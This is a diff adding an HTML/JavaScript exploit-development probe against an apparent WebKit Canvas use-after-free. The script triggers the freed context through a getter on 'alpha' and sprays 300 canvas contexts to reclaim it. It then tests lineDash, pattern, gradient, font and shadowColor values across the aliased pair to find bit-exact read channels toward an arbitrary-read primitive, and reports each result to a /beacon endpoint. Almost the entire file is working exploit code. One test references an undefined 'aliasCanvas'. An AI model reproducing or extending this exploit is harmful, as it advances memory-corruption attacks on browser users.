@@ -1,0 +1,144 @@
+<!--
+  p815v1 — string-backing pointer probe on the 14.23 Canvas UAF alias pair
+
+  Goal: determine whether any Canvas-state backing object carries a
+  POINTER that the cross-side read path DEREferences — the first
+  requirement of an arbitrary-read primitive (the p691 line).
+
+  Candidate pointer carriers in Canvas 2D state (14.10 bank + WebKit):
+    C1. ctx.font            — CSSFontSelector commit; the parsed CSS
+        font string allocates a FontDescription backed by a heap
+        struct; cross-side read = re-parse or cached values?
+    C2. ctx.createPattern(img, repetition) / createLinearGradient
+        — returns a JS object (CanvasPattern/Gradient) whose C++
+        backing is allocated at UAF-class size; the cross-side
+        fillStyle can be SET to a pattern/gradient JS object!
+    C3. ctx.lineDash = [...]  — array-backed float vector, size
+        controlled by array length: heap-sized, typed, and READ BACK
+        via getLineDash() — the most exact byte channel available
+        (Float64Array-style exact bits, count-controlled length!)
+    C4. ctx.fillStyle = gradientObj — an OBJECT crossing the UAF pair.
+
+  p815 tests (all safe-by-default; no unmapped dereference):
+    T1. lineDash exact-bits write/read across the pair with a
+        controlled float array — confirm 8-byte bit-exact channel.
+    T2. lineDash length difference across pair (cross-count read).
+    T3. fillStyle = pattern object cross: set an identity-created
+        pattern on ONE side, read fillStyle STRING on the other.
+    T4. fillStyle = gradient object cross, same as T3.
+    T5. font string cross: set font on one side, read on the other.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p815v1 - pointer-carrier map (lineDash/pattern/gradient/font)</title></head>
+<body><pre id="out">p815v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P815-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p815v1 start');
+
+var _b8=new ArrayBuffer(8),_f64=new Float64Array(_b8),_u32=new Uint32Array(_b8);
+function f2i(f){_f64[0]=f;return [_u32[1],_u32[0]];}
+function i2f(lo,hi){_u32[0]=lo>>>0;_u32[1]=hi>>>0;return _f64[0];}
+function f64hex(f){var p=f2i(f);var lo=('00000000'+p[1].toString(16)).slice(-8);var hi=('00000000'+p[0].toString(16)).slice(-8);return '0x'+hi+lo;}
+
+function triggerCanvasUAF(w,h){ /* p812 shape */ 
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* T1: lineDash bit-exactness cross */
+  var dash = [ i2f(0x41424344, 0x00000001), i2f(0x51525354, 0x00000002),
+               i2f(0x61626364, 0x00000003) ];
+  try{ alias.setLineDash(dash); }catch(e){ bk('T1-ERR','setLineDash '+e.message); }
+  var dashBack = null;
+  try{ dashBack = staleCtx.getLineDash(); }catch(e){ bk('T1-ERR','getLineDash '+e.message); }
+  if (dashBack && dashBack.length){
+    var hexes = [];
+    for (var d = 0; d < dashBack.length; d++) hexes.push(f64hex(dashBack[d]));
+    bk('T1','dash-back n='+dashBack.length+' ['+hexes.join(',')+']');
+  } else {
+    bk('T1','dash-back empty/length-0');
+  }
+
+  /* T2: lineDash length-difference cross (count channel) */
+  var many = [];
+  for (var m2 = 0; m2 < 40; m2++) many.push(5.5 + m2);
+  try{ alias.setLineDash(many); }catch(e){}
+  var back2 = null;
+  try{ back2 = staleCtx.getLineDash(); }catch(e){}
+  bk('T2','len-40-set, back n=' + (back2 ? back2.length : 'null') +
+     (back2 && back2.length ? ' first=' + f64hex(back2[0]) : ''));
+
+  /* T3: fillStyle = pattern object cross */
+  var pat = null;
+  try{
+    pat = alias.createPattern(aliasCanvas, 'repeat');
+    alias.fillStyle = pat;
+    var pRead = '';try{pRead=staleCtx.fillStyle;}catch(e){pRead='ERR';}
+    bk('T3','pattern-fillstyle-other-side="'+pRead+'"');
+  }catch(e){ bk('T3-ERR', e.message); }
+
+  /* T4: fillStyle = gradient object cross */
+  try{
+    var grad = alias.createLinearGradient(0,0,48,1);
+    grad.addColorStop(0,'#336699');
+    alias.fillStyle = grad;
+    var gRead='';try{gRead=staleCtx.fillStyle;}catch(e){gRead='ERR';}
+    bk('T4','gradient-fillstyle-other-side="'+gRead+'"');
+  }catch(e){ bk('T4-ERR', e.message); }
+
+  /* T5: font string cross */
+  try{
+    alias.font = 'italic 37px "Times New Roman"';
+    var fRead='';try{fRead=staleCtx.font;}catch(e){fRead='ERR';}
+    bk('T5','font-other-side="'+fRead+'"');
+  }catch(e){ bk('T5-ERR', e.message); }
+
+  /* T6: shadowColor string cross (string with alpha) */
+  try{
+    alias.shadowColor = 'rgba(1, 2, 3, 0.5)';
+    var scRead='';try{scRead=staleCtx.shadowColor;}catch(e){scRead='ERR';}
+    bk('T6','shadowColor-other-side="'+scRead+'"');
+  }catch(e){ bk('T6-ERR', e.message); }
+
+  bk('DONE','p815 v1 complete — pointer carrier map banked');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
